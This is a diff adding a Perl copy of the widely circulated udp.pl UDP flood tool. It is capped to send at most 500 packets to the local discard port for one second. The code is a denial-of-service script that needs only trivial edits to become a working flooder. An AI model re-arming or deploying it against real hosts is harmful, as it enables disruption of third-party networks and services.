@@ -1,0 +1,3 @@
+#!/usr/bin/perl
+# udp.pl as it goes around, sending to nobody.
+use Socket; use strict; my ($ip, $port, $size, $time) = ('127.0.0.1', 9, 64, 1); my ($iaddr, $endtime, $psize, $pport); $iaddr = inet_aton("$ip") or die "Cannot resolve hostname $ip\n"; $endtime = time() + ($time ? $time : 1000000); socket(flood, PF_INET, SOCK_DGRAM, 17); my $n = 0; print "Flooding $ip " . ($port ? $port : "random") . " port with " . ($size ? "$size-byte" : "random size") . " packets" . ($time ? " for $time seconds" : "") . "\n"; for (; time() <= $endtime && $n < 500;) { $psize = $size ? $size : int(rand(1024 - 64) + 64); $pport = $port ? $port : int(rand(65500)) + 1; send(flood, pack("a$psize", "flood"), 0, pack_sockaddr_in($pport, $iaddr)); $n++ } print "sent $n\n";
